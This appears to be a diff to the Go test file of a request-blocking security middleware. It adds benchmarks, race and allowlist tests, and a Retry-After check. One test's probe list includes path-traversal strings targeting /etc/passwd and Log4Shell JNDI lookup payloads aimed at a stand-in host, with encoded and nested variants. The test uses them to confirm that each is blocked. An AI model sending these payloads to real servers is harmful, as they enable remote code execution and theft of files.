@@ -8,6 +8,7 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"net/netip"
+	"strings"
 	"sync"
 	"testing"
 	"time"
@@ -249,6 +250,7 @@ func BenchmarkBouncerServeHTTP(b *testing.B) {
 	req := httptest.NewRequest(http.MethodGet, "http://app.local/api/items", nil)
 	req.RemoteAddr = "192.0.2.55:12345"
 
+	b.ReportAllocs()
 	b.ResetTimer()
 	for i := 0; i < b.N; i++ {
 		rec := httptest.NewRecorder()
@@ -331,6 +333,7 @@ func BenchmarkRadixTrieLookup20kCIDRs(b *testing.B) {
 	ipHit := netip.MustParseAddr("11.78.31.42")
 	ipMiss := netip.MustParseAddr("203.0.113.10")
 
+	b.ReportAllocs()
 	b.ResetTimer()
 	for i := 0; i < b.N; i++ {
 		if i%2 == 0 {
@@ -407,7 +410,10 @@ func TestHighConfidenceURLProbesAndZeroLogLGPD(t *testing.T) {
 		"http://app.local/wp-config.php",
 		"http://app.local/phpinfo",
 		"http://app.local/assets/../../etc/passwd",
+		"http://app.local/assets/..%2f..%2fetc/passwd",
 		"http://app.local/search?q=${jndi:ldap://evil.local/a}&secret=123",
+		"http://app.local/search?q=%24%7Bjndi%3Aldap://evil.local/a%7D&secret=456",
+		"http://app.local/search?q=${${lower:j}ndi:ldap://evil.local/a}",
 	}
 
 	for _, u := range probeURLs {
@@ -417,6 +423,21 @@ func TestHighConfidenceURLProbesAndZeroLogLGPD(t *testing.T) {
 		handler.ServeHTTP(rec, req)
 		if rec.Code != http.StatusForbidden {
 			t.Fatalf("expected 403 for probe %s, got %d", u, rec.Code)
+		}
+	}
+
+	// Legitimate search queries mentioning ../ or /.env must NOT false-positive
+	safeQueryURLs := []string{
+		"http://app.local/docs/search?q=../relative-imports",
+		"http://app.local/docs/search?q=how+to+use+/.env+files",
+	}
+	for _, u := range safeQueryURLs {
+		req := httptest.NewRequest(http.MethodGet, u, nil)
+		req.RemoteAddr = "203.0.113.79:5555"
+		rec := httptest.NewRecorder()
+		handler.ServeHTTP(rec, req)
+		if rec.Code != http.StatusOK {
+			t.Fatalf("expected 200 for safe query %s, got %d", u, rec.Code)
 		}
 	}
 
@@ -448,7 +469,7 @@ func TestHighConfidenceURLProbesAndZeroLogLGPD(t *testing.T) {
 			if ev.RuleHint == "bad_url_probe" {
 				foundHint = true
 			}
-			if ev.Path == "/search?q=${jndi:ldap://evil.local/a}&secret=123" || (len(ev.Path) > 0 && ev.Path[0] != '/') {
+			if strings.Contains(ev.Path, "?") || strings.Contains(ev.Path, "secret") || strings.Contains(ev.Path, "jndi") || (len(ev.Path) > 0 && ev.Path[0] != '/') {
 				t.Fatalf("LGPD violation: unsanitized path %q", ev.Path)
 			}
 		}
@@ -481,8 +502,8 @@ func TestLocalCircuitBreakerBurstAllowlistAndCardinalityCap(t *testing.T) {
 	if cb.Trip(ip3, now) {
 		t.Fatalf("ip3 beyond maxKeys must fail-open")
 	}
-	if len(cb.counts) != 2 {
-		t.Fatalf("expected map size capped at 2, got %d", len(cb.counts))
+	if cb.Len() != 2 {
+		t.Fatalf("expected map size capped at 2, got %d", cb.Len())
 	}
 	// Window reset after 5s
 	if cb.Trip(ip1, now+5) {
@@ -519,8 +540,9 @@ func TestLocalCircuitBreakerBurstAllowlistAndCardinalityCap(t *testing.T) {
 	cfg.BackendURL = backend.URL
 	cfg.APIKey = "test-key"
 	cfg.SyncInterval = "50ms"
-	cfg.FlushInterval = "5s"
+	cfg.FlushInterval = "1s"
 	cfg.LocalBurstLimit = 5
+	cfg.LocalBurstWindow = "7s"
 
 	handler, err := New(ctx, upstream, cfg, "cb-test")
 	if err != nil {
@@ -528,7 +550,7 @@ func TestLocalCircuitBreakerBurstAllowlistAndCardinalityCap(t *testing.T) {
 	}
 	time.Sleep(120 * time.Millisecond)
 
-	// Attacker sends 6 requests -> 6th returns 429 immediately
+	// Attacker sends 6 requests -> 6th returns 429 immediately with dynamic Retry-After
 	for i := 1; i <= 6; i++ {
 		req := httptest.NewRequest(http.MethodGet, "http://app.local/api", nil)
 		req.RemoteAddr = "203.0.113.88:1234"
@@ -537,8 +559,13 @@ func TestLocalCircuitBreakerBurstAllowlistAndCardinalityCap(t *testing.T) {
 		if i <= 5 && rec.Code != http.StatusOK {
 			t.Fatalf("req %d expected 200, got %d", i, rec.Code)
 		}
-		if i == 6 && rec.Code != http.StatusTooManyRequests {
-			t.Fatalf("req 6 expected 429, got %d", rec.Code)
+		if i == 6 {
+			if rec.Code != http.StatusTooManyRequests {
+				t.Fatalf("req 6 expected 429, got %d", rec.Code)
+			}
+			if got := rec.Header().Get("Retry-After"); got != "7" {
+				t.Fatalf("expected Retry-After=7 matching LocalBurstWindow, got %q", got)
+			}
 		}
 	}
 
@@ -552,4 +579,66 @@ func TestLocalCircuitBreakerBurstAllowlistAndCardinalityCap(t *testing.T) {
 			t.Fatalf("allowlisted req %d expected 200, got %d", i, rec.Code)
 		}
 	}
+}
+
+func TestColdStartSystemAllowlistAndLazyTrieReuse(t *testing.T) {
+	// Before any backend sync, loopback and RFC1918 MUST be allowlisted (Invariant #5)
+	cache := NewDecisionCache()
+	for _, raw := range []string{"127.0.0.1", "::1", "10.0.0.5", "172.16.10.2", "192.168.1.99"} {
+		ip := netip.MustParseAddr(raw)
+		if !cache.IsAllowlisted(ip, "app.local") {
+			t.Fatalf("expected %s to be allowlisted on cold start", raw)
+		}
+	}
+
+	now := time.Now().Unix()
+	cache.ApplySync([]DecisionChange{
+		{Rev: 1, Action: "ban", TargetType: "cidr", Target: "198.51.100.0/24", StatusCode: 403, ExpiresAt: now + 300},
+	}, nil, true, now)
+
+	snap1 := cache.snap.Load().(*DecisionSnapshot)
+
+	// IP-only delta with nil allowlist must reuse both immutable tries without rebuilding them
+	cache.ApplySync([]DecisionChange{
+		{Rev: 2, Action: "ban", TargetType: "ip", Target: "203.0.113.99", StatusCode: 403, ExpiresAt: now + 300},
+	}, nil, false, now)
+
+	snap2 := cache.snap.Load().(*DecisionSnapshot)
+	if snap1.cidrTrie != snap2.cidrTrie {
+		t.Fatalf("expected cidrTrie pointer to be reused when no CIDR changed")
+	}
+	if snap1.allowTrie != snap2.allowTrie {
+		t.Fatalf("expected allowTrie pointer to be reused when allowlist was omitted")
+	}
+}
+
+func TestConcurrentServeHTTPAndSyncRace(t *testing.T) {
+	cache := NewDecisionCache()
+	cb := newLocalCircuitBreaker(50, 5, defaultMaxBurstKeys)
+	now := time.Now().Unix()
+
+	var wg sync.WaitGroup
+	// Concurrent readers simulating ServeHTTP hot path
+	for g := 0; g < 16; g++ {
+		wg.Add(1)
+		go func(id int) {
+			defer wg.Done()
+			ip := netip.MustParseAddr(fmt.Sprintf("203.0.113.%d", (id%200)+1))
+			for i := 0; i < 200; i++ {
+				_, _, _ = cache.MatchOrAllowlisted(ip, "app.local", now)
+				_ = cb.Trip(ip, now)
+			}
+		}(g)
+	}
+	// Concurrent writer simulating syncWorker updates
+	wg.Add(1)
+	go func() {
+		defer wg.Done()
+		for i := 0; i < 50; i++ {
+			cache.ApplySync([]DecisionChange{
+				{Rev: int64(i + 1), Action: "ban", TargetType: "ip", Target: fmt.Sprintf("198.51.100.%d", (i%200)+1), StatusCode: 403, ExpiresAt: now + 300},
+			}, nil, false, now)
+		}
+	}()
+	wg.Wait()
 }
